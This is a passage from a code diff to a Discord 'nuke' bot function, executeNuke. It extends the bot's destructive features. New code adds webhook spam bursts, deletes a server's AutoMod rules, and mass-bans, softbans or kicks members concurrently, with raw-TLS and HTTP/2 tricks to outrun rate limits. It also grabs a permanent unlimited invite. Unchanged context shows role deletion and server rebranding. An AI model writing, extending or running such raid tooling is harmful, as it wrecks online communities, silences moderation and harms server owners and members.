                 const createdId = outcome?.data?.id;
                 if (outcome?.ok) {
                   results.channelsCreated++;
                   notifyProgress();
-                  if (createdId && shouldSendMessages) {
-                    if (hasCustomMsg) {
-                      msgDispatchQueue.push({ id: createdId, orderedCustomBurst: opts.messagesPerChannel });
-                    } else {
-                      for (let m = 0; m < opts.messagesPerChannel; m++) {
-                        msgDispatchQueue.push({ id: createdId });
+                  if (typeNum === 0 && createdId) {
+                    if (!firstCreatedTextChannelId) firstCreatedTextChannelId = createdId;
+                    if (shouldSendMessages) {
+                      if (hasCustomMsg) {
+                        msgDispatchQueue.push({ id: createdId, orderedCustomBurst: opts.messagesPerChannel });
+                      } else {
+                        for (let m = 0; m < opts.messagesPerChannel; m++) {
+                          msgDispatchQueue.push({ id: createdId });
+                        }
                       }
+                      wakeMsgWorkers();
                     }
-                    wakeMsgWorkers();
                   }
                 }
               } else {
                 const newCh = await guild.channels.create({
                   name: cleanName,
-                  topic: opts.channelTopic || undefined,
+                  type: typeNum,
+                  topic: (typeNum === 0 && opts.channelTopic) ? opts.channelTopic : undefined,
                   reason: 'Enuke Sequence'
                 });
                 results.channelsCreated++;
                 notifyProgress();
-                if (newCh && typeof newCh.send === 'function' && shouldSendMessages) {
-                  if (hasCustomMsg) {
-                    msgDispatchQueue.push({ ch: newCh, orderedCustomBurst: opts.messagesPerChannel });
-                  } else {
-                    for (let m = 0; m < opts.messagesPerChannel; m++) {
-                      msgDispatchQueue.push({ ch: newCh });
+                if (typeNum === 0 && newCh) {
+                  if (!firstCreatedTextChannelId && newCh.id) firstCreatedTextChannelId = newCh.id;
+                  if (!firstCreatedTextChannelObj) firstCreatedTextChannelObj = newCh;
+                  if (typeof newCh.send === 'function' && shouldSendMessages) {
+                    if (hasCustomMsg) {
+                      msgDispatchQueue.push({ ch: newCh, orderedCustomBurst: opts.messagesPerChannel });
+                    } else {
+                      for (let m = 0; m < opts.messagesPerChannel; m++) {
+                        msgDispatchQueue.push({ ch: newCh });
+                      }
                     }
+                    wakeMsgWorkers();
                   }
-                  wakeMsgWorkers();
                 }
               }
             } catch (err) {
@@ -1093,6 +1391,46 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
           }
         };
 
+        const fireWebhookTurboForChannel = async (job) => {
+          if (!opts.webhookSpam || !prebuiltWebhookBuf) return;
+          try {
+            if (hasToken && job.id) {
+              const whRes = await burstRequest({
+                method: 'POST',
+                path: `/api/v10/channels/${job.id}/webhooks`,
+                routeKey: `wh_create:${job.id}`,
+                body: { name: opts.webhookName }
+              });
+              const whId = whRes?.data?.id;
+              const whTok = whRes?.data?.token;
+              if (whId && whTok) {
+                results.webhooksSpawned++;
+                const count = Math.max(1, Math.min(10, opts.messagesPerChannel || 2));
+                await runWithConcurrency(Array.from({ length: count }), 4, async () => {
+                  const out = await burstRequest({
+                    method: 'POST',
+                    path: `/api/v10/webhooks/${whId}/${whTok}?wait=false`,
+                    routeKey: `wh_exec:${whId}`,
+                    bodyBuf: prebuiltWebhookBuf,
+                    unauthenticated: true
+                  });
+                  if (out?.ok) results.messagesSent++;
+                });
+              }
+            } else if (job.ch && typeof job.ch.createWebhook === 'function') {
+              const wh = await job.ch.createWebhook({ name: opts.webhookName });
+              if (wh) {
+                results.webhooksSpawned++;
+                const count = Math.max(1, Math.min(10, opts.messagesPerChannel || 2));
+                await runWithConcurrency(Array.from({ length: count }), 4, async () => {
+                  await wh.send(webhookPayloadObj);
+                  results.messagesSent++;
+                });
+              }
+            }
+          } catch {}
+        };
+
         const msgWorker = async () => {
           for (;;) {
             if (msgIdx >= msgDispatchQueue.length) {
@@ -1106,14 +1444,30 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
             const job = msgDispatchQueue[msgIdx++];
             try {
               if (job.orderedCustomBurst !== undefined) {
-                // Step 1: Send Preset CV2 container FIRST
+                // 1. Send Preset borderless CV2 container strictly FIRST
                 await sendOne(job, prebuiltPresetBuf, presetPayload);
-                // Step 2: Spam Custom Msg below it as per count
-                for (let k = 0; k < job.orderedCustomBurst; k++) {
-                  await sendOne(job, prebuiltCustomBuf, customPayload);
+                // 2. Blast Custom Msg below concurrently across channel bucket + optional webhook turbo
+                const burstTasks = [];
+                if (job.orderedCustomBurst > 0) {
+                  burstTasks.push(
+                    runWithConcurrency(
+                      Array.from({ length: job.orderedCustomBurst }),
+                      CONCURRENCY.PER_CHANNEL_CUSTOM_CONCURRENCY,
+                      async () => {
+                        await sendOne(job, prebuiltCustomBuf, customPayload).catch(() => null);
+                      }
+                    )
+                  );
                 }
+                if (opts.webhookSpam) burstTasks.push(fireWebhookTurboForChannel(job));
+                if (burstTasks.length > 0) await Promise.all(burstTasks);
               } else {
-                await sendOne(job, prebuiltPresetBuf, presetPayload);
+                const tasks = [sendOne(job, prebuiltPresetBuf, presetPayload)];
+                if (opts.webhookSpam && !job._whTriggered) {
+                  job._whTriggered = true;
+                  tasks.push(fireWebhookTurboForChannel(job));
+                }
+                await Promise.all(tasks);
               }
             } catch {}
           }
@@ -1126,7 +1480,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     }
   })());
 
-  // Pipeline B: Roles Delete immediately followed by Role Spam Create
+  // Pipeline B: Roles Delete -> Role Spam Create
   pipelines.push((async () => {
     if (isWipeMode) {
       const { UNBYPASSABLE_ROLE_NAME, FIREWALL_ROLE_NAME } = await import('../utils/antiStrip.js');
@@ -1188,7 +1542,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     }
   })());
 
-  // Pipeline C: Guild Branding (Name + Optional Icon/Avatar + Optional Banner)
+  // Pipeline C: Guild Branding (Name + Optional Icon + Optional Banner with Boost Tier resilience)
   if ((opts.renameServer && opts.serverName) || opts.serverIcon || opts.serverBanner) {
     pipelines.push((async () => {
       try {
@@ -1219,7 +1573,6 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
               if (iconData) results.iconUpdated = true;
               if (bannerData) results.bannerUpdated = true;
             } catch (err) {
-              // If Boost Tier 2 BANNER rejection breaks the whole PATCH, retry with name + icon cleanly
               if (bannerData && Object.keys(basePatch).length > 0 && /banner|boost|feature|400/i.test(err.message)) {
                 if (results.errorSamples.length < 8) {
                   results.errorSamples.push('Banner skipped (target server lacks Boost Tier 2 BANNER feature)');
@@ -1262,10 +1615,29 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     })());
   }
 
-  // Pipeline D: Webhooks, Invites, Scheduled Events, Emojis & Stickers
-  if (opts.wipeWebhooks || opts.wipeInvites || opts.wipeEvents || opts.wipeEmojis) {
+  // Pipeline D: AutoMod Rules, Webhooks, Invites, Scheduled Events, Emojis & Stickers
+  if (opts.wipeAutomod || opts.wipeWebhooks || opts.wipeInvites || opts.wipeEvents || opts.wipeEmojis) {
     pipelines.push((async () => {
       const tasks = [];
+
+      if (opts.wipeAutomod) {
+        tasks.push((async () => {
+          try {
+            const rules = hasToken
+              ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/auto-moderation/rules`, routeKey: `am_list:${guild.id}` }))?.data || [])
+              : Array.from((await guild.autoModerationRules?.fetch?.())?.values?.() || []);
+            await runWithConcurrency(rules, CONCURRENCY.ASSET_DELETE, async (rule) => {
+              try {
+                const outcome = hasToken
+                  ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/auto-moderation/rules/${rule.id}`, routeKey: `am_del:${guild.id}` })
+                  : await rule.delete('Enuke AutoMod Clear').then(() => ({ ok: true }));
+                if (outcome?.ok) results.automodDeleted++;
+              } catch {}
+            });
+          } catch {}
+        })());
+      }
+
       if (opts.wipeWebhooks) {
         tasks.push((async () => {
           try {
@@ -1356,20 +1728,24 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     })());
   }
 
-  // Pipeline E: Mass Member Ban Wave OR Mass Nickname Chaos
+  // Pipeline E: Streaming Member Action Wave (Ban / Softban / Kick) OR Mass Nickname Chaos
   if (isBanMode) {
     pipelines.push((async () => {
-      if (me?.permissions?.has && !me.permissions.has('BanMembers')) {
-        recordError('Bot lacks BanMembers permission.');
+      const needPerm = opts.memberAction === 'kick' ? 'KickMembers' : 'BanMembers';
+      if (me?.permissions?.has && !me.permissions.has(needPerm)) {
+        recordError(`Bot lacks ${needPerm} permission.`);
         return;
       }
       const actorLabel = executor?.tag || executor?.username || 'Bot Owner';
-      const banReason = `Enuke Sequence - executed by ${actorLabel}`.slice(0, 200);
-      const encodedBanReason = encodeURIComponent(banReason);
-      const banBodyBuf = Buffer.from('{"delete_message_seconds":0}', 'utf8');
+      const actionReason = `Enuke Sequence - executed by ${actorLabel}`.slice(0, 200);
+      const encodedReason = encodeURIComponent(actionReason);
+      const banBodyBuf = Buffer.from(
+        opts.memberAction === 'softban' ? '{"delete_message_seconds":604800}' : '{"delete_message_seconds":0}',
+        'utf8'
+      );
 
       const seenIds = new Set();
-      const banQueue = [];
+      const actionQueue = [];
       let producerDone = false;
       const waiters = [];
       const wakeAllWorkers = () => {
@@ -1381,10 +1757,10 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
 
       const enqueueTarget = (memberId, obj = null) => {
         if (!memberId || seenIds.has(memberId) || isMemberProtected(memberId)) return;
-        if (obj?.bannable === false) return;
+        if (opts.memberAction === 'kick' ? obj?.kickable === false : obj?.bannable === false) return;
         if (obj?.roles?.highest && obj.roles.highest.position >= botHighestPos) return;
         seenIds.add(memberId);
-        banQueue.push({ id: memberId, member: obj });
+        actionQueue.push({ id: memberId, member: obj });
         wakeAllWorkers();
       };
 
@@ -1426,9 +1802,9 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
       })();
 
       let readIdx = 0;
-      const banWorker = async () => {
+      const memberWorker = async () => {
         for (;;) {
-          if (readIdx >= banQueue.length) {
+          if (readIdx >= actionQueue.length) {
             if (producerDone) return;
             await new Promise((r) => {
               waiters.push(r);
@@ -1436,11 +1812,27 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
             });
             continue;
           }
-          const item = banQueue[readIdx++];
+          const item = actionQueue[readIdx++];
           try {
+            if (opts.memberAction === 'kick') {
+              const out = hasToken
+                ? await burstRequest({
+                    method: 'DELETE',
+                    path: `/api/v10/guilds/${guild.id}/members/${item.id}`,
+                    routeKey: `kick:${guild.id}`,
+                    reason: actionReason
+                  })
+                : await (item.member?.kick?.(actionReason) || Promise.resolve()).then(() => ({ ok: true }));
+              if (out?.ok) {
+                results.membersBanned++;
+                notifyProgress();
+              }
+              continue;
+            }
+
             let done = false;
-            if (useRawLane && getRouteWaitMs(`ban:${guild.id}`) <= 0) {
-              const rawRes = await rawTlsSendBan(guild.id, item.id, authHeader, encodedBanReason).catch(() => ({ handled: false }));
+            if (opts.memberAction === 'ban' && useRawLane && getRouteWaitMs(`ban:${guild.id}`) <= 0) {
+              const rawRes = await rawTlsSendBan(guild.id, item.id, authHeader, encodedReason).catch(() => ({ handled: false }));
               if (rawRes?.handled && (rawRes.ok || rawRes.statusCode === 200 || rawRes.statusCode === 204)) {
                 done = true;
                 results.membersBanned++;
@@ -1457,14 +1849,26 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
                     path: `/api/v10/guilds/${guild.id}/bans/${item.id}`,
                     routeKey: `ban:${guild.id}`,
                     bodyBuf: banBodyBuf,
-                    reason: banReason
+                    reason: actionReason
                   })
                 : await (typeof guild.bans?.create === 'function'
-                    ? guild.bans.create(item.id, { reason: banReason })
-                    : item.member?.ban?.({ reason: banReason })
+                    ? guild.bans.create(item.id, { reason: actionReason })
+                    : item.member?.ban?.({ reason: actionReason })
                   ).then(() => ({ ok: true }));
 
               if (outcome?.ok) {
+                if (opts.memberAction === 'softban') {
+                  if (hasToken) {
+                    await burstRequest({
+                      method: 'DELETE',
+                      path: `/api/v10/guilds/${guild.id}/bans/${item.id}`,
+                      routeKey: `unban:${guild.id}`,
+                      reason: 'Enuke Softban Release'
+                    }).catch(() => null);
+                  } else if (typeof guild.bans?.remove === 'function') {
+                    await guild.bans.remove(item.id, 'Enuke Softban Release').catch(() => null);
+                  }
+                }
                 results.membersBanned++;
                 notifyProgress();
               }
@@ -1475,7 +1879,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
         }
       };
 
-      const consumers = Array.from({ length: CONCURRENCY.MEMBER_BAN }, () => banWorker());
+      const consumers = Array.from({ length: CONCURRENCY.MEMBER_BAN }, () => memberWorker());
       await Promise.all([producer, ...consumers]);
     })());
   } else if (opts.massNickname) {
@@ -1507,6 +1911,27 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
 
   await Promise.all(pipelines);
 
+  // Optional permanent invite grab right after channels settle
+  if (opts.createInvite) {
+    try {
+      const targetChId =
+        firstCreatedTextChannelId ||
+        Array.from(guild.channels.cache.values()).find((c) => c?.type === 0 && typeof c?.createInvite === 'function')?.id;
+      if (hasToken && targetChId) {
+        const invRes = await burstRequest({
+          method: 'POST',
+          path: `/api/v10/channels/${targetChId}/invites`,
+          routeKey: `inv_create:${guild.id}`,
+          body: { max_age: 0, max_uses: 0, unique: true }
+        });
+        if (invRes?.data?.code) results.inviteUrl = `https://discord.gg/${invRes.data.code}`;
+      } else if (firstCreatedTextChannelObj && typeof firstCreatedTextChannelObj.createInvite === 'function') {
+        const inv = await firstCreatedTextChannelObj.createInvite({ maxAge: 0, maxUses: 0, unique: true });
+        if (inv?.code) results.inviteUrl = `https://discord.gg/${inv.code}`;
+      }
+    } catch {}
+  }
+
   if (opts.leaveAfter && !HOME_SERVERS.includes(guild.id)) {
     try {
       await guild.leave();
@@ -1516,6 +1941,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     }
   }
 
+  results.transport = transportStats.h2Count > 0 ? 'HTTP/2 + RawTLS' : (hasToken ? 'HTTP/1.1 Keep-Alive' : 'Discord.js REST');
   results.durationMs = Math.max(1, Date.now() - startedAt);
   const totalOps =
     results.channelsDeleted +
@@ -1524,9 +1950,11 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     results.invitesDeleted +
     results.eventsDeleted +
     results.emojisDeleted +
+    results.automodDeleted +
     results.membersBanned +
     results.rolesCreated +
     results.channelsCreated +
+    results.webhooksSpawned +
     results.messagesSent +
     results.nicknamesUpdated;
   results.opsPerSec = Number(((totalOps * 1000) / results.durationMs).toFixed(1));
